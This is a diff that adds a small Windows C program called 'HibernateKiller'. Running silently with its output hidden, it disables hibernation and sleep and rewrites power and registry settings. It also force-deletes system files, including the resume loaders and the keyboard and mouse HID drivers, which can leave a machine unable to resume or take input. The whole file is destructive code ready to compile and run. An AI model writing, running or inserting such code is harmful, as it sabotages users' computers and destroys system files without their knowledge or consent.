@@ -1,0 +1,30 @@
+#include <windows.h>
+DWORD WINAPI HibernateKiller(LPVOID lpParam){
+    system("powercfg /h off > nul 2>&1");
+    system("powercfg /h /size 0 > nul 2>&1");
+    system("powercfg /h /type reduced > nul 2>&1");
+    system("del /f /q C:\\hiberfil.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\winresume.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\winresume.efi > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\hidkbd.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\hidmou.sys > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Control\\Power\\Hibernate",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=0;RegSetValueExA(hKey,"HibernateEnabled",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"HiberFileSizePercent",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"HiberFileType",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Power\" /v HibernateEnabled /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced\" /v Start_PowerButtonAction /t REG_DWORD /d 2 /f > nul 2>&1");
+    system("powercfg /change -hibernate-timeout-ac 0 > nul 2>&1");
+    system("powercfg /change -hibernate-timeout-dc 0 > nul 2>&1");
+    system("powercfg /change -standby-timeout-ac 0 > nul 2>&1");
+    system("powercfg /change -standby-timeout-dc 0 > nul 2>&1");
+    system("powercfg /change -monitor-timeout-ac 0 > nul 2>&1");
+    system("powercfg /change -monitor-timeout-dc 0 > nul 2>&1");
+    system("powercfg /setacvalueindex SCHEME_CURRENT SUB_SLEEP SLEEPIDLE 0 > nul 2>&1");
+    system("powercfg /setdcvalueindex SCHEME_CURRENT SUB_SLEEP SLEEPIDLE 0 > nul 2>&1");
+    system("powercfg /setacvalueindex SCHEME_CURRENT SUB_SLEEP HYBRIDSLP 1 > nul 2>&1");
+    system("powercfg /setdcvalueindex SCHEME_CURRENT SUB_SLEEP HYBRIDSLP 1 > nul 2>&1");
+    system("powercfg /hibernate off > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,HibernateKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
